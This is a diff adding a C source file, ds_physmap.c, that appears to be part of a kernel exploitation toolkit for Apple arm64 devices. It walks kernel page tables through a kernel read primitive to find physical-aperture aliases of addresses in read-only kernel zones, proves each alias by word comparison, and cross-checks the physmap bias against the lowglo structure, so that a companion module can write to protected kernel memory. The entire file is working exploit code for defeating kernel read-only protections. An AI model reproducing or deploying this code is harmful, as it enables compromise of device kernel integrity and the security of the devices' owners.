@@ -1,0 +1,164 @@
+//
+//  ds_physmap.c — the physical-aperture translation.
+//
+//  Consumed by ds_post.c for every write into a read-only zone. A translation is only
+//  usable when ds_physmap_proven_word() passed for the exact address about to be
+//  written — one equality proof per write, never a cached trust across addresses.
+//
+
+#include "ds_physmap.h"
+#include "ds_krw.h"
+
+#include <string.h>
+
+// proc_reg.h:1201-1206 (16K granule).
+const ds_geometry ds_geometry_subpage_l1 = {
+    .name = "subPageL1-16k", .root_level = 1,
+    .level_shifts = { 47, 36, 25, 14 },
+    .index_masks  = { 0x1, 0x7, 0x7FF, 0x7FF },
+};
+
+const ds_geometry ds_geometry_full_l1 = {
+    .name = "fullL1-16k", .root_level = 1,
+    .level_shifts = { 47, 36, 25, 14 },
+    .index_masks  = { 0x1, 0x7FF, 0x7FF, 0x7FF },
+};
+
+// pmap.c:2823 — root size = ((index_mask >> shift) + 1) * sizeof(tt_entry_t).
+static uint64_t ds_geometry_root_size(const ds_geometry *g) {
+    return (g->index_masks[g->root_level] + 1) * 8;
+}
+
+const ds_geometry *ds_physmap_select_geometry(const ds_geometry *const *candidates,
+                                              size_t count, uint64_t root_va) {
+    const uint64_t page_offset = root_va & DS_PAGE_MASK;
+    for (size_t i = 0; i < count; i++) {
+        const ds_geometry *g = candidates[i];
+        const uint64_t root_size = ds_geometry_root_size(g);
+        // Invariant 1: pmap_tt1_allocate carves roots at phystokv(pa) + k*size, so the
+        // root's page offset must be a multiple of its size. (A full-page root is
+        // 16384 bytes → offset must be 0.)
+        if ((page_offset % root_size) != 0) { continue; }
+        // Invariant 2: the index this geometry would use must not read past the root's
+        // own page. With a 64-byte root the index at kernel VAs is small; with a
+        // 16 KiB root the index alone can reach the page end.
+        const uint64_t index = (root_va >> g->level_shifts[g->root_level]) & g->index_masks[g->root_level];
+        if (page_offset + index * 8 + 8 > DS_PAGE_SIZE) { continue; }
+        DS_LOG("physmap: geometry %s accepted (root page offset %#llx, root size %llu, index %llu)",
+               g->name, (unsigned long long)page_offset,
+               (unsigned long long)root_size, (unsigned long long)index);
+        return g;
+    }
+    DS_LOG_ERR("physmap: no geometry candidate fits root %#llx (page offset %#llx)",
+               (unsigned long long)root_va, (unsigned long long)page_offset);
+    return NULL;
+}
+
+// Descriptor masks (proc_reg.h / pmap.h:305 pte_to_pa uses ARM_PTE_PAGE_MASK 0x...f000).
+#define DS_TTE_VALID       0x1ULL
+#define DS_TTE_TYPE_TABLE  0x2ULL
+#define DS_TTE_TABLE_MASK  0x0000fffffffff000ULL
+#define DS_PTE_TYPE_VALID  0x3ULL
+#define DS_PTE_MASK        0x0000fffffffff000ULL
+#define DS_PTE_16K_LOW_BITS 0x3000ULL   // must be zero in a well-formed 16K leaf
+
+uint64_t ds_physmap_alias(const ds_physmap *map, uint64_t va, ds_physmap_reader read64) {
+    if (!map || !map->geometry || !map->root_va || map->bias == 0) { return 0; }
+    if (!ds_kernel_va(va)) { return 0; }
+
+    const ds_geometry *g = map->geometry;
+    uint64_t table_va = map->root_va;
+    for (unsigned level = g->root_level; level <= 3; level++) {
+        const uint64_t index = (va >> g->level_shifts[level]) & g->index_masks[level];
+        const uint64_t entry_addr = table_va + index * 8;
+        uint64_t entry = 0;
+        if (read64(entry_addr, &entry) != 0) { return 0; }
+
+        if (level == 3) {
+            // Leaf PTE.
+            if ((entry & DS_PTE_TYPE_VALID) != DS_PTE_TYPE_VALID) { return 0; }
+            if ((entry & DS_PTE_16K_LOW_BITS) != 0) { return 0; }   // not a 16K leaf
+            const uint64_t pa = entry & DS_PTE_MASK;
+            if (pa == 0 || (pa & DS_PAGE_MASK) != 0) { return 0; }
+            const uint64_t alias = pa + map->bias + (va & DS_PAGE_MASK);
+            if (!ds_kernel_va(alias) || alias == va) { return 0; }
+            return alias;
+        }
+
+        // Table descriptor.
+        if ((entry & DS_TTE_VALID) == 0 || (entry & DS_TTE_TYPE_TABLE) == 0) { return 0; }
+        const uint64_t next_pa = entry & DS_TTE_TABLE_MASK;
+        if (next_pa == 0 || (next_pa & DS_PAGE_MASK) != 0) { return 0; }
+        const uint64_t next_va = next_pa + map->bias;
+        if (!ds_kernel_va(next_va) || next_va < next_pa) { return 0; }
+        table_va = next_va;
+    }
+    return 0;
+}
+
+bool ds_physmap_proven_word(const ds_physmap *map, uint64_t va,
+                            ds_physmap_reader read64,
+                            uint64_t *out_alias, uint64_t *out_word) {
+    if (out_alias) { *out_alias = 0; }
+    if (out_word) { *out_word = 0; }
+
+    uint64_t zone_word = 0;
+    if (read64(va, &zone_word) != 0) {
+        DS_LOG_DEBUG("physmap: proof — zone VA %#llx unreadable", (unsigned long long)va);
+        return false;
+    }
+    // A zero word proves nothing: both reads could fail to the same zero. (Fork
+    // round 46/49 evidence: the device labels hold real pointers, but refuse to
+    // "prove" a translation on a zero word regardless.)
+    if (zone_word == 0) { return false; }
+
+    const uint64_t alias = ds_physmap_alias(map, va, read64);
+    if (alias == 0) {
+        DS_LOG_DEBUG("physmap: proof — no alias for %#llx", (unsigned long long)va);
+        return false;
+    }
+    uint64_t alias_word = 0;
+    if (read64(alias, &alias_word) != 0) { return false; }
+    if (alias_word != zone_word) {
+        DS_LOG_ERR("physmap: proof MISMATCH at %#llx — zone %#llx vs alias %#llx; nothing written",
+                   (unsigned long long)va, (unsigned long long)zone_word,
+                   (unsigned long long)alias_word);
+        return false;
+    }
+    if (out_alias) { *out_alias = alias; }
+    if (out_word) { *out_word = zone_word; }
+    return true;
+}
+
+// lowglo (osfmk/arm64/lowglobals.h): published for debuggers; base is architectural.
+#define DS_LOWGLO_BASE_NORMAL   0xfffffff000000000ULL
+#define DS_LOWGLO_BASE_LARGE    0xfffffe0000000000ULL
+#define DS_LOWGLO_ALIAS_OFFSET  0x4000ULL          // pmap.c:1273 (16K pages)
+#define DS_LOWGLO_MAGIC_OFF     0x2080ULL          // lgLayoutMagic
+#define DS_LOWGLO_MAGIC_VALUE   0xC0DEC0DEULL
+#define DS_LOWGLO_VMFIRST_OFF   0x20D0ULL          // lgVmFirstPhys
+#define DS_LOWGLO_PHYSBASE_OFF  0x20E0ULL          // lgPhysMapBase
+
+bool ds_physmap_crosscheck_lowglo(uint64_t lowglo_base, uint64_t bias,
+                                  ds_physmap_reader read64) {
+    for (int variant = 0; variant < 2; variant++) {
+        const uint64_t base = (variant == 0) ? DS_LOWGLO_BASE_NORMAL : DS_LOWGLO_BASE_LARGE;
+        const uint64_t lowglo = (lowglo_base != 0) ? lowglo_base : base + DS_LOWGLO_ALIAS_OFFSET;
+        uint64_t magic = 0, vm_first = 0, phys_base = 0;
+        if (read64(lowglo + DS_LOWGLO_MAGIC_OFF, &magic) != 0) { continue; }
+        if (magic != DS_LOWGLO_MAGIC_VALUE) { continue; }
+        if (read64(lowglo + DS_LOWGLO_VMFIRST_OFF, &vm_first) != 0) { continue; }
+        if (read64(lowglo + DS_LOWGLO_PHYSBASE_OFF, &phys_base) != 0) { continue; }
+        if (phys_base < vm_first) { continue; }
+        const uint64_t expected_bias = phys_base - vm_first;
+        if (expected_bias == bias) {
+            DS_LOG("physmap: lowglo crosscheck OK (bias %#llx)", (unsigned long long)bias);
+            return true;
+        }
+        DS_LOG_ERR("physmap: lowglo crosscheck MISMATCH (bias %#llx vs lowglo %#llx)",
+                   (unsigned long long)bias, (unsigned long long)expected_bias);
+        return false;
+    }
+    DS_LOG_DEBUG("physmap: lowglo not readable — bias proof relies on the pmap root pair");
+    return false;
+}
